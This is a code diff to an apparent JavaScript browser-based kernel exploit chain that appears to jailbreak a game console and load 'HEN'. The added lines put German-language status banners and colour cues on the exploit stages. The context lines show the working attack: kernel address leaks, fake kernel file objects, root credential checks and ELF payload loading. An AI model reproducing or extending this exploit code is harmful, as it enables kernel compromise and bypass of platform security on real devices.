@@ -120,6 +120,16 @@ function p756Str(s) {
   return p;
 }
 function p756Sync(tag, data) { try { send_beacon_sync(tag, data); } catch (e) {} }
+function p756Banner(step, text) {
+  try { if (typeof poc_screen === 'function') poc_screen('\n================ P756 STATUS ' + step + ' ================\n>>> ' + text + '\n========================================================'); } catch (e) {}
+}
+function p756Retry(reason) {
+  try { p756Banner('RETRY', '*** ' + reason + ' ***\n>>> User\'s Guide mit CIRCLE komplett schliessen, kurz warten, dann mit CROSS neu oeffnen.'); } catch (e) {}
+  try { document.body.style.background = '#3b1118'; const c = document.getElementById('console'); if (c) c.style.background = '#3b1118'; } catch (e) {}
+}
+function p756OkBg() {
+  try { document.body.style.background = '#0c2419'; const c = document.getElementById('console'); if (c) c.style.background = '#0c2419'; } catch (e) {}
+}
 
 // Optional Tester-mode handoff: the Tester server injects HEN_AUTOLOAD_URL into
 // index.html.  After a successful probe, ask the local socksrv (TCP 9021) to
@@ -1512,6 +1522,8 @@ function poc_done() {
       note = `kBase=0x${kBase.toString(16)}|k24=0x${k24.toString(16)}|kfakeA=0x${kfakeA.toString(16)}|kfakeB=0x${kfakeB.toString(16)}|realFp=0x${realFp.toString(16)}|fops=0x${fops.toString(16)}|slide=0x${q.slide.toString(16)}|readSafe=${q.readSafe ? 1 : 0}|twentyTwo=${q.twentyTwo ? 1 : 0}|base=${basePath}|tbPg=${tb.pg}|tbOff=0x${tb.s.toString(16)}|tbFp=${tb.fp}|tbCnt=${tb.count}/${tb.total}|cands=${tb.cands.join('+')}`;
     } else note = `no-tail-or-tb tails=${c1.tails.length} tb=${tb ? 1 : 0}`;
     p756Sync('P756E', `firstDup=${start}|lastDup=${end}|range=${start}..${end}:${cnt}:${q.closeEnabled ? 1 : 0}|mpc2=${mpc2}|mpg2=${mpg2}|tr2=${tr2}|c1cap8k=${c1.cap8k.join(',')}|c1cap16k=${c1.cap16k.join(',')}|c1tails=${q.leakCand.join(';')}|c1pages=${c1.pages}|c2cap8k=${c2.cap8k.join(',')}|c2cap16k=${c2.cap16k.join(',')}|c2tails=${c2.tails.map(t => `p${t.pg}:0x${t.val}:z${t.zero}`).join(';')}|c2pages=${c2.pages}|c1ptrs=${c1.ptrs.join(',')}|c2ptrs=${c2.ptrs.join(',')}|note=${note}|err=${err}`);
+    if (q.leakCand.length > 0) p756Banner('3/7', 'Tail-Reclaim TREFFER: ' + q.leakCand[0]);
+    else p756Retry('Tail-Reclaim MISS - kein Tail gefunden.');
     return false;
   }
   if (R === 16) {
@@ -1530,6 +1542,9 @@ function poc_done() {
     if (hit >= 0 && (hit < q.firstDup || hit + (P756_RUNLEN - 1) > q.lastDup)) { hit = -1; hitSlot = -1; }
     q.hitFd = hit; q.hitSlot = hitSlot;
     p756Sync('P756F', `ready=${q.exploitReady ? 1 : 0}|p24=${q.p24pg}|c2=${q.p24FromC2 ? 1 : 0}|tbB=${q.tbBpg}|tbOff=0x${q.tbOff.toString(16)}|slot=${hitSlot}|ncand=${q.candFds.length}|kfake=0x${q.fakeK.toString(16)}|want=${q.wantFake}|hit=${hit}|ok=${hit >= 0 ? 1 : 0}|vals=${vals.join(',')}|wc=${wc},${wcb}|rc=${rc},${rcb}|sub=${sa},${sb}|sl=${sla},${slb}|err=${err}`);
+    if (hit >= 0) p756Banner('4/7', 'Fake-File HIT: fd=' + hit + ' (Slot ' + hitSlot + ')');
+    else if (!q.exploitReady) p756Retry('FEHLGESCHLAGEN: kein Tail/Kandidat gefunden.');
+    else p756Retry('Kandidat verfehlt (hit=-1) - kein Fake-File-Hit.');
     if (q.pageBOrig) write_buffer(q.pat, q.pageBOrig);
     return false;
   }
@@ -2413,6 +2428,7 @@ function poc_done() {
       const err = p756ReadErrno(v, q);
       if (R === P756_ROUNDS - 1) {
         p756Sync('P756$', `leak=${q.leak}|slide=0x${q.slide.toString(16)}|ready=${q.exploitReady ? 1 : 0}|hit=${q.hitFd}|rootOk=${q.rootOk ? 1 : 0}|pid=${q.pid}|dmap=0x${q.dmapBase.toString(16)}|alias=0x${q.dmapAlias.toString(16)}|pageOk=${q.pageOk ? 1 : 0}|aliasOk=${q.aliasOk ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|rootFinal=${q.dbgRootFinal ? 1 : 0}|cleanup=${q.cleanupCur}|rangeEnd=${q.cleanupEnd}|testOk=${q.testOk ? 1 : 0}|copyOk=${q.pageCopyOk ? 1 : 0}|gpuDirect=${q.gpuDirectOk ? 1 : 0}|liveCred=0x${q.liveCred.toString(16)}|jitBits=${q.jitBitsOk ? 1 : 0}|jxOk=${q.jxOk ? 1 : 0}|elfOk=${q.elfOk ? 1 : 0}|elfSrc=${q.elfSrc}|elfErr=${q.elfErr}|elfLoads=${q.elfLoads}|elfRela=${q.elfRela}|elfSym=${q.elfSym}|elfUnres=${q.elfUnresolved}|chunksOk=${q.jxChunksOk}|imageOk=${q.jxImageOk ? 1 : 0}|rxWr=${q.rxWr}|bssEndOk=${q.bssEndOk ? 1 : 0}|stubOk=${q.stubOk ? 1 : 0}|dlOk=${q.dlOk ? 1 : 0}|dlOut=0x${q.dlOut.toString(16)}|entryOut=${q.entryOut}|entryOk=${q.jxEntryOk ? 1 : 0}|kpM=${q.kpMaster}|kpV=${q.kpVictim}|kpP=${q.kpPipe0},${q.kpPipe1}|kpipe=0x${q.kpPipeFile.toString(16)}|kdata=0x${q.kpKdata.toString(16)}|jxOff=0x${q.jxOff.toString(16)}|res=${q.resMode}|resOk=${q.resOk ? 1 : 0}|resCnt=${q.resCount}|jxRet=0x${q.jxRet.toString(16)}|jxRetOk=${q.jxRetOk ? 1 : 0}|jxPidOk=${q.jxPidOk ? 1 : 0}|jxNotifyOk=${q.jxNotifyOk ? 1 : 0}|jxSumOk=${q.jxSumOk ? 1 : 0}|jxRelocOk=${q.jxRelocOk ? 1 : 0}|jxMallocOk=${q.jxMallocOk ? 1 : 0}|jxStrlenOk=${q.jxStrlenOk ? 1 : 0}|jxMem=0x${q.jxMem.toString(16)}|phase=${q.phase}|err=${err}`);
+        if (q.exploitReady && q.dbgRootFinal && q.jxOk && (q.verifyOk || q.jxEntryOk)) { p756Banner('7/7', "ERFOLG - Exploit abgeschlossen. HEN wird geladen ... (User's Guide offen lassen)"); p756OkBg(); } else p756Retry('Exploit fehlgeschlagen.');
         if (q.exploitReady && q.verifyOk && q.dbgRootFinal && q.jxOk) {
           try { p756HenAutoload(); } catch (e) {}
         }
